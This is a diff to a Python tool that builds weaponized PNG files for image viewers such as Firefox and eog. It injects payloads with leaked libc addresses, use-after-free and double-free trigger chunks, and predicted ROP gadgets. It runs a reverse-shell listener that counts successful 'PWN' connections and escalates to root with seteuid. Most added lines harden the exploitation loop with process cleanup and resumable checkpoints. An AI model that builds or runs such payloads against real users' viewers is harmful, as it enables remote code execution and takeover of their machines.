@@ -18,6 +18,7 @@ import signal  # For process suspension control
 import asyncio  # For async I/O server
 import socket  # For network operations
 import multiprocessing  # For per-connection reverse-shell workers
+from multiprocessing import Value, Process
 import sys
 from typing import Optional, List, Dict, Union, Callable, Tuple
 import torch # For ML model
@@ -59,9 +60,7 @@ IEND_CHUNK = b'\x49\x45\x4e\x44\xae\x42\x60\x82'
 _suspended_viewer_processes = {}  # key: unique_id:file_path, value: {'pid': int, 'process': subprocess.Popen} 
 _suspended_viewer_lock = threading.Lock()  # To synchronize access to the suspended viewer processes dictionary
 
-
- 
-def get_png_consumer_compile_command(source_path: str = "png_consumer.c", output_path: str = "./png_consumer", machine: Optional[str] = None) -> List[str]:
+def get_png_consumer_compile_cmand(source_path: str = "png_consumer.c", output_path: str = "./png_consumer", machine: Optional[str] = None) -> List[str]:
     """Return the compiler command used to build png_consumer with suitable flags for the host architecture."""
     compiler = os.environ.get("CC", "gcc")
     machine_name = (machine or platform.machine() or "").lower()
@@ -75,6 +74,18 @@ def get_png_consumer_compile_command(source_path: str = "png_consumer.c", output
     cmd.extend(["-Wall", "-Wextra", source_path, "-o", output_path, "-lpng", "-lz"])
     return cmd
 
+def get_png_consumer_compile_command(source_path: str = "png_consumer.c", output_path: str = "./png_consumer", machine: Optional[str] = None) -> List[str]: 
+    """Return the compiler command used to build png_consumer with suitable flags for the host architecture."""
+    compiler = os.environ.get("CC", "gcc")
+    machine_name = (machine or platform.machine() or "").lower()
+    cmd = [compiler]
+
+    if "aarch64" in machine_name or "arm64" in machine_name or machine_name.startswith("arm"):
+        cmd.extend(["-O2", "-march=armv8-a", "-mtune=cortex-a53"])
+    else:
+        cmd.extend(["-O2"])
+    cmd.extend(["-Wall", "-Wextra", source_path, "-o", output_path, "-lpng", "-lz"])
+    return cmd
 
 def ensure_png_consumer_built(source_path: str = "png_consumer.c", output_path: str = "./png_consumer", machine: Optional[str] = None) -> str:
     """Build png_consumer when needed with architecture-aware flags."""
@@ -185,8 +196,7 @@ def copy_media_folder(source: str, target: str) -> None:
                         shutil.copy2(os.path.join(root, file), os.path.join(target, rel_path, file))
                 except Exception as e:
                         logger.error(f"Error copying {file}: {e}")
-                
-
+ 
 def calculate_png_crc(chunk_type: bytes, data: bytes) -> bytes:
     """Calculate the CRC-32 for a PNG chunk.
     
@@ -207,12 +217,28 @@ def calculate_png_crc(chunk_type: bytes, data: bytes) -> bytes:
 # Async Payload Server (Replaces netcat listener with in-process async I/O)
 # ============================================================================
 
+pwn_count = Value('i',0)
+connect_count=Value('i',0)
+
 def _handle_listener_connection(socket_fd: int, log_file: Optional[str], addr: tuple, connection_id: int) -> None:
     """Worker process that accepts data from a client socket, logs it, and sends a response."""
     sock = None
+    global pwn_count
+    global connect_count
+
+    with pwn_count.get_lock():
+        pwn_count.value+=1
+    with connect_count.get_lock():
+        connect_count.value+=1
+
+    logger.debug(f'[Debug] Connected  : {connect_count.value} , PWN : {pwn_count.value} ') 
+
+
+
     try:
         sock = socket.fromfd(socket_fd, socket.AF_INET, socket.SOCK_STREAM)
         os.close(socket_fd)
+        socket_fd = -1
         sock.settimeout(2.0)
         sock.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
 
@@ -255,6 +281,11 @@ def _handle_listener_connection(socket_fd: int, log_file: Optional[str], addr: t
     except Exception as exc:
         logger.debug(f"Listener worker failed for {addr}: {exc}")
     finally:
+        if socket_fd >= 0:
+            try:
+                os.close(socket_fd)
+            except OSError:
+                pass
         if sock is not None:
             try:
                 sock.shutdown(socket.SHUT_WR)
@@ -264,6 +295,8 @@ def _handle_listener_connection(socket_fd: int, log_file: Optional[str], addr: t
                 sock.close()
             except OSError:
                 pass
+    with connect_count.get_lock():
+        connect_count.value-=1
 
 
 class AsyncPayloadServer:
@@ -306,64 +339,63 @@ class AsyncPayloadServer:
             args=(dup_fd, self.log_file, addr, connection_id),
             daemon=True,
         )
-        proc.start()
+        try:
+            proc.start()
+        except Exception:
+            os.close(dup_fd)
+            raise
+        finally:
+            # The child receives its own descriptor during start(); the parent
+            # must close its duplicate immediately.
+            try:
+                os.close(dup_fd)
+            except OSError:
+                pass
         with self.log_lock:
             self.active_children.append(proc)
 
         self._append_log(f"[{time.time()}] spawned worker {proc.pid} for {addr}\n")
         writer.close()
 
+    def _reap_children(self) -> None:
+        """Reap completed connection workers and discard their references."""
+        with self.log_lock:
+            remaining = []
+            for child in self.active_children:
+                if child.is_alive():
+                    remaining.append(child)
+                else:
+                    child.join(timeout=0)
+                    try:
+                        child.close()
+                    except (ValueError, AttributeError):
+                        pass
+            self.active_children = remaining
+
     async def handle_client(self, reader: asyncio.StreamReader, writer: asyncio.StreamWriter):
         """Handle an incoming connection by spinning up a real worker process."""
         addr = writer.get_extra_info('peername')
         logger.info(f"Connection from {addr}")
+        try:
+            with self.log_lock:
+                self.connection_count += 1
+                self.last_connection_time = time.time()
 
-        with self.log_lock:
-            self.connection_count += 1
-            self.last_connection_time = time.time()
-
-        self._append_log(f"[{time.time()}] Connection from {addr}\n")
-        self._spawn_handler(writer, addr)
-        await asyncio.sleep(0.05)
+            self._append_log(f"[{time.time()}] Connection from {addr}\n")
+            self._reap_children()
+            self._spawn_handler(writer, addr)
+            await asyncio.sleep(0.05)
+        except Exception as exc:
+            logger.warning(f"Listener connection setup failed for {addr}: {exc}")
+        finally:
+            if not writer.is_closing():
+                writer.close()
+            try:
+                await writer.wait_closed()
+            except (ConnectionError, OSError) as exc:
+                logger.debug(f"Listener writer close failed for {addr}: {exc}")
         return None
 
-    async def start(self):
-        """Start the async server."""
-        try:
-            self.server = await asyncio.start_server(
-                self.handle_client,
-                '127.0.0.1',
-                self.port,
-                reuse_address=True,
-            )
-
-            logger.info(f"Async payload server listening on port {self.port}")
-
-            while self.running:
-                if self.shutdown_event and self.shutdown_event.is_set():
-                    logger.debug("Async server received shutdown signal")
-                    break
-                try:
-                    await asyncio.wait_for(asyncio.sleep(0.1), timeout=0.1)
-                except asyncio.TimeoutError:
-                    pass
-        except OSError as e:
-            logger.error(f"Async server port error (port {self.port} may be in use): {e}")
-            self.running = False
-        except Exception as e:
-            logger.error(f"Async server error: {e}")
-            self.running = False
-        finally:
-            self.running = False
-            if self.server:
-                self.server.close()
-
-    def stop(self):
-        """Stop the async server."""
-        self.running = False
-        if self.server:
-            self.server.close()
-    
     async def start(self):
         """Start the async server."""
         try:
@@ -396,6 +428,17 @@ class AsyncPayloadServer:
             self.running = False
             if self.server:
                 self.server.close()
+                await self.server.wait_closed()
+            self._reap_children()
+            for child in self.active_children:
+                if child.is_alive():
+                    child.terminate()
+                child.join(timeout=1)
+                try:
+                    child.close()
+                except (ValueError, AttributeError):
+                    pass
+            self.active_children.clear()
     
     def stop(self):
         """Stop the async server."""
@@ -413,6 +456,7 @@ def _run_async_server(port: int, log_file: str, shutdown_event: threading.Event 
         shutdown_event: Event to signal graceful shutdown.
         server_holder: Dict to store server reference for status queries (e.g., connection_count).
     """
+    loop = None
     try:
         loop = asyncio.new_event_loop()
         asyncio.set_event_loop(loop)
@@ -427,7 +471,15 @@ def _run_async_server(port: int, log_file: str, shutdown_event: threading.Event 
         if server_holder is not None:
             server_holder['server'] = None
         try:
-            loop.close()
+            if 'server' in locals():
+                server.stop()
+            if loop is not None and not loop.is_closed():
+                pending = asyncio.all_tasks(loop)
+                for task in pending:
+                    task.cancel()
+                if pending:
+                    loop.run_until_complete(asyncio.gather(*pending, return_exceptions=True))
+                loop.close()
         except Exception as e:
             logger.debug(f"Error closing event loop: {e}")
 
@@ -572,8 +624,11 @@ def find_viewer_pid_with_file(viewer_name: str, file_path: str) -> Optional[int]
                 logger.warning("Continuing with limited access, some viewer processes may not be detected.")
                 
         #set uid to 0 to gain sudo permissions for process introspection
-        if os.geteuid() != 0:
-            os.seteuid(0)
+        try:
+            if os.geteuid() != 0:
+                os.seteuid(0)
+        except PermissionError as e:
+            print (f"Ignoring permission error: {e} ") 
             
         
         for proc in psutil.process_iter(['pid', 'name', 'cmdline']):
@@ -795,6 +850,13 @@ def _stop_process_and_collect_output(proc: Optional[subprocess.Popen], viewer_na
             pass
     except Exception as exc:
         logger.debug(f"Error stopping viewer process {viewer_name}: {exc}")
+    finally:
+        for stream in (getattr(proc, "stdout", None), getattr(proc, "stderr", None)):
+            if stream is not None and not stream.closed:
+                try:
+                    stream.close()
+                except Exception:
+                    pass
 
     return stdout_text, stderr_text
 
@@ -1394,14 +1456,34 @@ def cleanup_defunct_processes():
         for child in children:
             try:
                 child_name = child.name().lower()
-                if any(token in child_name for token in ['nc', 'netcat', 'png_consumer']):
+                if any(token in child_name for token in ['nc', 'netcat', 'png_consumer','firefox','eog','xdg-open']):
                     if child.status() == psutil.STATUS_ZOMBIE:
-                        logger.info(f"Cleaning up defunct process {child.pid} ({child_name})")
-                        child.wait()  # Reap the zombie
+                        # A zombie has already exited; signals cannot terminate it.
+                        # Only its parent can reap it, so wait here instead.
+                        logger.info(f"Reaping defunct process {child.pid} ({child_name})")
+                        child.wait(timeout=1)
             except (psutil.NoSuchProcess, psutil.AccessDenied):
                 continue
     except ImportError:
         # psutil not available, try basic approach
+        try:
+
+            for any in ['nc', 'netcat', 'png_consumer','firefox','eog','xdg-open']:
+                result = subprocess.run(['pgrep', '-f', any], capture_output=True, text=True, timeout=5)
+                if result.returncode == 0:
+                    pids = result.stdout.strip().split('\n')
+                    for pid in pids:
+                        try:
+                            # Check if process is defunct
+                            with open(f'/proc/{pid}/stat', 'r') as f:
+                                stat = f.read()
+                                if '<defunct>' in stat:
+                                    logger.info(f"Found defunct process {pid} ({any}), attempting cleanup")
+                                    subprocess.run(['kill', '-15', pid], timeout=2)
+                        except:
+                            pass
+        except:
+            pass
         try:
             result = subprocess.run(['pgrep', '-f', 'nc.*-l.*-k'], 
                                   capture_output=True, text=True, timeout=5)
@@ -1438,6 +1520,7 @@ def start_netcat_listener(port: int = 24444, log_dir: str = os.path.join("logs",
         log_dir: Directory for logs (default logs/files/netcat for backward compatibility).
         use_async: Use async server (True) or netcat fallback (False).
     """
+    log_f = None
     try:
         if not os.path.isabs(log_dir):
             log_dir = os.path.join(ROOT_DIR, log_dir)
@@ -1462,10 +1545,8 @@ def start_netcat_listener(port: int = 24444, log_dir: str = os.path.join("logs",
                 if async_proc.poll() is not None:
                     raise RuntimeError("Async server failed to start")
                 
-                # Open log file handle for compatibility
-                log_f = open(nc_output_file, 'a')
                 logger.info(f"✓ Async payload server started successfully on port {port}; logging to {nc_output_file}")
-                return async_proc, nc_output_file, log_f
+                return async_proc, nc_output_file, None
             
             except Exception as e:
                 logger.warning(f"Async server startup failed ({type(e).__name__}: {e}), falling back to netcat listener")
@@ -1474,60 +1555,59 @@ def start_netcat_listener(port: int = 24444, log_dir: str = os.path.join("logs",
         # Fallback to netcat
         logger.info(f"Starting netcat listener on port {port}")
         
-        # Open log file for appending
-        
+        # Open log file for appending. The file descriptor is transferred to the child process,
+        # so any extra handle is explicitly closed before returning.
         log_f = open(nc_output_file, 'w')
-        
-        # Try ncat first (better timeout support), fall back to nc
-        ncat_executable = shutil.which("ncat")
-        nc_executable = shutil.which("nc") or shutil.which("netcat")
-        
-        if ncat_executable:
-            # ncat has per-connection timeout: -w sets read timeout
-            nc_cmd = [ncat_executable, "-l", "-k", "-v", "-p", str(port), "-w", "2"]
-            logger.info(f"Using ncat with 2-second per-connection timeout on port {port}")
-        elif nc_executable:
-            # Use nc with timeout wrapper: timeout command kills connection after read
-            nc_cmd = [nc_executable, "-l", "-k", "-v", "-p", str(port)]
-            logger.info(f"Using nc (netcat) on port {port}")
-        else:
+        try:
+            # Try ncat first (better timeout support), fall back to nc
+            ncat_executable = shutil.which("ncat")
+            nc_executable = shutil.which("nc") or shutil.which("netcat")
+            
+            if ncat_executable:
+                # ncat has per-connection timeout: -w sets read timeout
+                nc_cmd = [ncat_executable, "-l", "-k", "-v", "-p", str(port), "-w", "2"]
+                logger.info(f"Using ncat with 2-second per-connection timeout on port {port}")
+            elif nc_executable:
+                # Use nc with timeout wrapper: timeout command kills connection after read
+                nc_cmd = [nc_executable, "-l", "-k", "-v", "-p", str(port)]
+                logger.info(f"Using nc (netcat) on port {port}")
+            else:
+                raise FileNotFoundError("Neither ncat nor nc found in PATH; unable to start listener")
+            
+            # Set up environment to prevent buffering issues
+            env = os.environ.copy()
+            env['PYTHONUNBUFFERED'] = '1'
+            
+            nc_process = subprocess.Popen(
+                nc_cmd,
+                stdout=log_f,
+                stderr=subprocess.STDOUT,
+                env=env,
+                text=True,
+                bufsize=1,  # Line-buffered output 
+            )
             log_f.close()
-            raise FileNotFoundError("Neither ncat nor nc found in PATH; unable to start listener")
-        
-        # Set up environment to prevent buffering issues
-        env = os.environ.copy()
-        env['PYTHONUNBUFFERED'] = '1'
-        
-        nc_process = subprocess.Popen(
-            nc_cmd,
-            stdout=log_f,
-            stderr=subprocess.STDOUT,
-            env=env,
-            text=True,
-            bufsize=1,  # Line-buffered output 
-        )
-        log_f.close()
-        # Give process a moment to start
-        time.sleep(0.2)
-        
-        # Verify process started successfully
-        if nc_process.poll() is not None:
-            raise RuntimeError(f"Netcat process exited immediately with code {nc_process.returncode}")
-        
-        logger.info(f"Started netcat listener on port {port}; logging to {nc_output_file}")
-        
-        return nc_process, nc_output_file, log_f
+            log_f = None
+            # Give process a moment to start
+            time.sleep(0.2)
+            
+            # Verify process started successfully
+            if nc_process.poll() is not None:
+                raise RuntimeError(f"Netcat process exited immediately with code {nc_process.returncode}")
+            
+            logger.info(f"Started netcat listener on port {port}; logging to {nc_output_file}")
+            return nc_process, nc_output_file, None
+        except Exception:
+            if log_f is not None and not log_f.closed:
+                log_f.close()
+            raise
     
     except Exception as e:
         logger.error(f"Failed to start payload listener: {e}")
         raise e
     finally:
-        # Ensure log file is closed if it was opened
-        try:
-            if 'log_f' in locals() and not log_f.closed:
-                log_f.close()
-        except Exception:
-            pass
+        if log_f is not None and not log_f.closed:
+            log_f.close()
 
     
 
@@ -1572,6 +1652,80 @@ def verify_netcat_connection(nc_process: Union[subprocess.Popen, AsyncServerProc
     return False
 
 MAX_OPEN_FILES = 100000 # Arbitrary high limit to prevent resource exhaustion during fuzzing
+
+
+def is_process_defunct(pid: int) -> bool:
+    """Return whether *pid* is a zombie (``<defunct>``) process."""
+    try:
+        status = psutil.Process(pid).status()
+        return status == psutil.STATUS_ZOMBIE
+    except (psutil.NoSuchProcess, psutil.AccessDenied, ValueError):
+        return False
+
+
+def gracefully_shutdown_process(proc, timeout: float = 5.0) -> None:
+    """Stop and reap a child process, escalating only when necessary."""
+    if proc is None:
+        return
+    try:
+        if proc.poll() is None:
+            proc.terminate()
+        proc.wait(timeout=timeout)
+    except subprocess.TimeoutExpired:
+        try:
+            proc.kill()
+            proc.wait(timeout=timeout)
+        except (OSError, subprocess.TimeoutExpired):
+            logger.warning("Unable to fully reap process %s", getattr(proc, "pid", "unknown"))
+    except (OSError, ChildProcessError):
+        # It may already have exited; wait once more where possible to reap it.
+        try:
+            proc.wait(timeout=0)
+        except Exception:
+            pass
+
+
+def _atomic_json_write(path: str, data: Dict) -> None:
+    """Write JSON state atomically so a killed worker cannot corrupt it."""
+    path = os.path.abspath(path)
+    os.makedirs(os.path.dirname(path), exist_ok=True)
+    temporary = f"{path}.{os.getpid()}.tmp"
+    with open(temporary, "w", encoding="utf-8") as handle:
+        json.dump(data, handle, indent=2, sort_keys=True)
+        handle.flush()
+        os.fsync(handle.fileno())
+    os.replace(temporary, path)
+
+
+def _load_json_state(path: str) -> Dict:
+    try:
+        with open(path, encoding="utf-8") as handle:
+            state = json.load(handle)
+        return state if isinstance(state, dict) else {}
+    except (FileNotFoundError, json.JSONDecodeError, OSError):
+        return {}
+
+
+def respawn_fuzzer_process(argv: List[str], old_process=None):
+    """Gracefully reap *old_process* and start a clean worker with fresh resources."""
+    gracefully_shutdown_process(old_process)
+    worker_argv = [arg for arg in argv if arg != "--_fuzzer-worker"]
+    worker_argv.append("--_fuzzer-worker")
+    venv_python = os.path.expanduser("~/nvenv/bin/python")
+    python_executable = venv_python if os.path.exists(venv_python) else sys.executable
+    env = os.environ.copy()
+    if old_process is not None:
+        env["FUZZER_RESUME_CHECKPOINT"] = "1"
+    else:
+        env.pop("FUZZER_RESUME_CHECKPOINT", None)
+    return subprocess.Popen(
+        [python_executable, os.path.abspath(__file__), *worker_argv],
+        close_fds=True,
+        start_new_session=True,
+        env=env,
+    )
+
+
 def ensure_netcat_listener_state(fuzzer_instance) -> Tuple[Union[subprocess.Popen, AsyncServerProcess], str, object]:
     """Ensure payload listener (async or netcat) exists and is running before fuzzing."""
     import psutil
@@ -1604,6 +1758,14 @@ def ensure_netcat_listener_state(fuzzer_instance) -> Tuple[Union[subprocess.Pope
                     listener.kill()
                 except:
                     pass
+
+            stale_log = getattr(fuzzer_instance, 'netcat_log_f', None)
+            if stale_log is not None and not stale_log.closed:
+                try:
+                    stale_log.close()
+                except Exception:
+                    logger.debug("Unable to close stale listener log handle", exc_info=True)
+            fuzzer_instance.netcat_log_f = None
     
     # Start new listener
     nc_process, nc_output_file, log_f = start_netcat_listener()
@@ -1812,7 +1974,7 @@ def verify_payload_execution(
     """
     Verify payload execution by analyzing the following indicators:
 
-        1. Net‑cat listener logs (only the newest file).
+        1. netcat listener logs (only the newest file).
         2. System logs via journalctl or incremental syslog scanning.
         3. Small, readable log files that might contain the trigger.
            (e.g. /tmp, /var/log/daemon.log, etc.)
@@ -1864,6 +2026,7 @@ def log_validated_payload_to_tensorboard(writer: SummaryWriter, image_path: str,
     """
     Logs a validated payload image and its details to TensorBoard.
     """
+    img = None
     try:
         # Load image
         img = Image.open(image_path)
@@ -1878,6 +2041,12 @@ def log_validated_payload_to_tensorboard(writer: SummaryWriter, image_path: str,
         logger.info(f"Logged validated payload to TensorBoard: {image_path} for {viewer_name}/{fuzz_type}")
     except Exception as e:
         logger.error(f"Error logging validated payload to TensorBoard for {image_path}: {e}")
+    finally:
+        if img is not None:
+            try:
+                img.close()
+            except Exception:
+                pass
 
 def save_trajectory_database(results: List[Dict], output_dir: str):
     """
@@ -2828,6 +2997,10 @@ def inject_payload_with_leaks(file_path: str, payload: Union[str, bytes], trigge
     }
 
     try:
+        resolved_unique_id = str(unique_id) if unique_id is not None else f"auto_{fuzz_type}_{int(time.time() * 1000)}"
+        unique_id = resolved_unique_id
+        debug_info["unique_id"] = unique_id
+
         orig_payload = payload
         if isinstance(orig_payload, str): 
             orig_payload = orig_payload.encode()
@@ -2938,6 +3111,14 @@ def inject_payload_with_leaks(file_path: str, payload: Union[str, bytes], trigge
                 content[iend_start:iend_start] = length + b"tEXt" + chunk_data + calculate_png_crc(b"tEXt", chunk_data)
                 iend_index = content.find(IEND_CHUNK)
                 iend_start = iend_index - 4
+
+            uaf_chunks = [(b"UAF_Use", b"U"), (b"UAF_Free", b"F"), (b"UAF_Alloc", b"A")]
+            for key, data in uaf_chunks:
+                chunk_data = key + b"\x00" + data
+                length = len(chunk_data).to_bytes(4, 'big')
+                content[iend_start:iend_start] = length + b"tEXt" + chunk_data + calculate_png_crc(b"tEXt", chunk_data)
+                iend_index = content.find(IEND_CHUNK)
+                iend_start = iend_index - 4
             
             if leaks.get("system"):
                 final_payload = leaks["system"].to_bytes(8, 'little') + final_payload
@@ -3034,9 +3215,10 @@ def inject_payload_with_leaks(file_path: str, payload: Union[str, bytes], trigge
             final_payload += b"\x00FITNESS_OK\n"
         
         trigger_fuzz_types = {"overflow", "double_free", "uaf", "metadata_trigger", "optimization_bypass"}
+        trigger_id_bytes = str(unique_id).encode("utf-8", errors="surrogateescape")
         if fuzz_type in trigger_fuzz_types:
             trigger_key = b"TriggerPayload"
-            trigger_data = trigger_key + b"\x00" + unique_id.encode()
+            trigger_data = trigger_key + b"\x00" + trigger_id_bytes
             trigger_len = len(trigger_data).to_bytes(4, 'big')
             trigger_chunk = trigger_len + b"tEXt" + trigger_data + calculate_png_crc(b"tEXt", trigger_data)
             content[iend_start:iend_start] = trigger_chunk
@@ -3044,7 +3226,7 @@ def inject_payload_with_leaks(file_path: str, payload: Union[str, bytes], trigge
             iend_start = iend_index - 4
         if fuzz_type == "double_free":
             trigger_key = b"DoubleFree_Trigger"
-            trigger_data = trigger_key + b"\x00" + unique_id.encode()
+            trigger_data = trigger_key + b"\x00" + trigger_id_bytes
             trigger_len = len(trigger_data).to_bytes(4, 'big')
             trigger_chunk = trigger_len + b"tEXt" + trigger_data + calculate_png_crc(b"tEXt", trigger_data)
             content[iend_start:iend_start] = trigger_chunk
@@ -3192,6 +3374,31 @@ class UnifiedFuzzer:
         self.ml_model: Optional[VAEGAN] = None
         self.data_processor = None # data_processor module
         self.crash_monitor_last_read_pos = 0 # For /var/log/apport.log
+        self._resume_state_path = None
+        self._resume_state = {"completed": []}
+
+    def _begin_resume_state(self, output_dir: str) -> None:
+        """Load the atomic checkpoint used by the supervisor when restarting us."""
+        self._resume_state_path = os.path.join(output_dir, ".fuzzing_state.json")
+        if os.environ.get("FUZZER_RESUME_CHECKPOINT") == "1":
+            self._resume_state = _load_json_state(self._resume_state_path)
+        else:
+            self._resume_state = {"completed": []}
+        self._resume_state.setdefault("completed", [])
+
+    def _combination_key(self, file_path: str, viewer_name: str, fuzz_type: str) -> str:
+        return "\x1f".join((os.path.abspath(file_path), viewer_name, fuzz_type))
+
+    def _combination_completed(self, file_path: str, viewer_name: str, fuzz_type: str) -> bool:
+        return self._combination_key(file_path, viewer_name, fuzz_type) in self._resume_state.get("completed", [])
+
+    def _mark_combination_completed(self, file_path: str, viewer_name: str, fuzz_type: str) -> None:
+        key = self._combination_key(file_path, viewer_name, fuzz_type)
+        completed = self._resume_state.setdefault("completed", [])
+        if key not in completed:
+            completed.append(key)
+        if self._resume_state_path:
+            _atomic_json_write(self._resume_state_path, self._resume_state)
 
     def predict_gadget_addresses(self, pid, elf_features, viewer_name):
         # Allow prioritization via environment variable PRIORITIZE_CHAIN (e.g., 'VOP')
@@ -3223,6 +3430,12 @@ class UnifiedFuzzer:
         if self.netcat_process and self.netcat_process.poll() is None:
             return self.netcat_process, self.netcat_output_file, self.netcat_log_f
 
+        if self.netcat_log_f is not None and not self.netcat_log_f.closed:
+            try:
+                self.netcat_log_f.close()
+            except Exception:
+                logger.debug("Unable to close stale listener log handle", exc_info=True)
+        self.netcat_log_f = None
         os.makedirs(self.netcat_log_dir, exist_ok=True)
         self.netcat_process, self.netcat_output_file, self.netcat_log_f = start_netcat_listener(port=self.netcat_port, log_dir=self.netcat_log_dir)
         return self.netcat_process, self.netcat_output_file, self.netcat_log_f
@@ -3749,6 +3962,7 @@ class UnifiedFuzzer:
         if not os.path.exists(viewer_path):
             logger.error(f"Viewer executable not found: {viewer_path}")
             return None
+        viewer_process = None
         try:
             cmd = viewer_cmd_full + [file_path]
             viewer_process = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.PIPE, env=env)
@@ -3772,6 +3986,8 @@ class UnifiedFuzzer:
             return viewer_pid
         except Exception as e:
             logger.error(f"Failed to start viewer {viewer_path}: {e}")
+            if viewer_process is not None:
+                _stop_process_and_collect_output(viewer_process, os.path.basename(viewer_path))
             return None
     
     def resume_viewer_process(self, unique_id: str, file_path: str) -> bool:
@@ -4809,6 +5025,7 @@ class UnifiedFuzzer:
 
     def _run_png_consumer_direct(self, file_path: str, unique_id: str, capture_output: bool = False) -> tuple[int, Optional[str]]:
         """Run png_consumer directly and optionally capture crash output."""
+        proc = None
         try:
             cmd = ["./png_consumer", file_path]
             if capture_output:
@@ -4818,7 +5035,8 @@ class UnifiedFuzzer:
                     return proc.returncode, stdout
                 except subprocess.TimeoutExpired:
                     proc.kill()
-                    return -1, None
+                    stdout, _ = proc.communicate(timeout=5)
+                    return proc.returncode, stdout
             else:
                 proc = subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
                 try:
@@ -4826,10 +5044,16 @@ class UnifiedFuzzer:
                     return proc.returncode, None
                 except subprocess.TimeoutExpired:
                     proc.kill()
+                    proc.wait(timeout=5)
                     return -1, None
         except Exception as e:
             logger.error(f"Error running png_consumer: {e}")
             return -1, None
+        finally:
+            if proc is not None:
+                for stream in (proc.stdout, proc.stderr):
+                    if stream is not None and not stream.closed:
+                        stream.close()
 
     def _run_png_consumer_overflow_sanity_check(self, file_path: str, output_dir: str) -> bool:
         """Performs a quick sanity check on png_consumer using overflow and reverse-shell payload execution."""
@@ -4962,6 +5186,7 @@ class UnifiedFuzzer:
         base_file_name = os.path.basename(file_path)
         output_dir = os.path.join(os.path.dirname(file_path), "fuzz_results_single")
         os.makedirs(output_dir, exist_ok=True)
+        self._begin_resume_state(output_dir)
 
         sanity_passed = self._run_png_consumer_overflow_sanity_check(file_path, output_dir)
         all_results.append({
@@ -4992,8 +5217,12 @@ class UnifiedFuzzer:
         os.makedirs(png_consumer_output_dir, exist_ok=True)
 
         for fuzz_type in self.weaknesses:
+            if self._combination_completed(file_path, png_consumer_viewer["name"], fuzz_type):
+                logger.info("Resuming: skipping completed combination %s/%s", png_consumer_viewer["name"], fuzz_type)
+                continue
             combo_results = self._fuzz_single_combination(file_path, base_file_name, png_consumer_viewer, fuzz_type, png_consumer_output_dir, invalid_fuzz_types_for_consumer)
             all_results.extend(combo_results)
+            self._mark_combination_completed(file_path, png_consumer_viewer["name"], fuzz_type)
             # Propagate invalid fuzz types
             for res in combo_results:
                 if res["status"] == "CRASHED_INVALID_WEAKNESS":
@@ -5003,7 +5232,7 @@ class UnifiedFuzzer:
         logger.info(f"Starting parallel fuzzing for other viewers on {base_file_name}...")
         other_viewers = [v for v in self.viewers if v["name"] != "png_consumer"]
         
-        tasks = []
+        tasks = {}
         with concurrent.futures.ThreadPoolExecutor(max_workers=os.cpu_count() * 2) as executor:
             for viewer in other_viewers:
                 invalid_fuzz_types_for_viewer = set() # Keep track of invalid types per viewer for this folder run
@@ -5011,12 +5240,15 @@ class UnifiedFuzzer:
                 os.makedirs(viewer_output_dir, exist_ok=True)
                 for fuzz_type in self.weaknesses:
                     # Only fuzz with valid types
-                    if fuzz_type not in invalid_fuzz_types_for_consumer: # Also consider global invalidations from consumer
-                        tasks.append(executor.submit(self._fuzz_single_combination, file_path, base_file_name, viewer, fuzz_type, viewer_output_dir, invalid_fuzz_types_for_viewer))
+                    if fuzz_type not in invalid_fuzz_types_for_consumer and not self._combination_completed(file_path, viewer["name"], fuzz_type): # Also consider global invalidations from consumer
+                        future = executor.submit(self._fuzz_single_combination, file_path, base_file_name, viewer, fuzz_type, viewer_output_dir, invalid_fuzz_types_for_viewer)
+                        tasks[future] = (file_path, viewer["name"], fuzz_type)
             
             for future in concurrent.futures.as_completed(tasks):
                 combo_results = future.result()
                 all_results.extend(combo_results)
+                combo_file, combo_viewer, combo_fuzz_type = tasks[future]
+                self._mark_combination_completed(combo_file, combo_viewer, combo_fuzz_type)
                 # The invalid_fuzz_types_for_viewer set is passed by reference, so it's updated directly within _fuzz_single_combination.
                 # No need to explicitly propagate here.
 
@@ -5033,6 +5265,7 @@ class UnifiedFuzzer:
         request_sudo_if_needed()
         target_base_dir = f"infected_media_unified_{self.platform_id}"
         os.makedirs(target_base_dir, exist_ok=True)
+        self._begin_resume_state(target_base_dir)
 
         # Reconcile all previous trajectory contexts (--single and --platform runs)
         self._reconcile_all_previous_runs()
@@ -5054,7 +5287,7 @@ class UnifiedFuzzer:
         # Proceed with fuzzing if sanity check passes
         logger.info(f"Fuzzing platform: {self.platform_id}")
         
-        tasks = []
+        tasks = {}
         # Max workers can be adjusted based on system resources.
         # Using a ThreadThreadPoolExecutor for I/O-bound tasks (running external commands).
         with concurrent.futures.ThreadPoolExecutor(max_workers=os.cpu_count() * 2) as executor:
@@ -5072,11 +5305,17 @@ class UnifiedFuzzer:
                     
                     # Submit each (file, viewer, fuzz_type) combination as a separate task
                     for fuzz_type in self.weaknesses:
-                        tasks.append(executor.submit(self._fuzz_single_combination, full_png_path, png_file, viewer, fuzz_type, viewer_output_dir, invalid_fuzz_types_for_viewer))
+                        if self._combination_completed(full_png_path, viewer_name, fuzz_type):
+                            logger.info("Resuming: skipping completed combination %s/%s/%s", png_file, viewer_name, fuzz_type)
+                            continue
+                        future = executor.submit(self._fuzz_single_combination, full_png_path, png_file, viewer, fuzz_type, viewer_output_dir, invalid_fuzz_types_for_viewer)
+                        tasks[future] = (full_png_path, viewer_name, fuzz_type)
             
             for future in concurrent.futures.as_completed(tasks):
                 combo_results = future.result()
                 all_results.extend(combo_results)
+                combo_file, combo_viewer, combo_fuzz_type = tasks[future]
+                self._mark_combination_completed(combo_file, combo_viewer, combo_fuzz_type)
                 # The invalid_fuzz_types_for_viewer set is passed by reference, so it's updated directly within _fuzz_single_combination.
                 # No need to explicitly propagate here.
 
@@ -5100,6 +5339,7 @@ class UnifiedFuzzer:
 
 def main():
     parser = argparse.ArgumentParser()
+    parser.add_argument("--_fuzzer-worker", action="store_true", help=argparse.SUPPRESS)
     parser.add_argument("--source", type=str, default="generated_image_samples", help="Source directory for PNG files (for folder fuzzing).")
     parser.add_argument("--platform", type=str, default=platform.platform().lower().replace("-", "_"), help="Platform identifier.")
     parser.add_argument("--single", type=str, help="Path to a single PNG file to fuzz.")
@@ -5117,6 +5357,26 @@ def main():
         parser.error("Cannot use --legacy and --intelligent simultaneously. Choose one or neither.")
     if args.advisor and args.intelligent:
         parser.error("Cannot use --advisor and --intelligent simultaneously. Advisor logs suggestions, Intelligent applies them.")
+
+    if not args._fuzzer_worker:
+        worker_args = [arg for arg in sys.argv[1:] if arg != "--_fuzzer-worker"]
+        worker = respawn_fuzzer_process(worker_args)
+        logger.info("Fuzzer supervisor started worker PID %s", worker.pid)
